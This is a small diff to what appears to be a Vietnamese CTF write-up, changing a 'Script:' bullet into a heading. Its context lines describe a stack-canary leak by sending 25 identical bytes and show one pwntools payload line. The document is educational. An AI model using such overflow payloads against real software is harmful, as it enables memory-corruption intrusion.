@@ -64,7 +64,7 @@ Gửi vào payload với 25 kí tự giống nhau để nối chuỗi tới cana
 
 <img width="926" height="492" alt="image" src="https://github.com/user-attachments/assets/3a691a02-bb3a-40bb-843a-186d2c19e019" />
 
-- Script:
+### Script:
 
 ```py
 p.sendafter(b'>',b'A'*0x19)     #payload 25 bytes 'A'
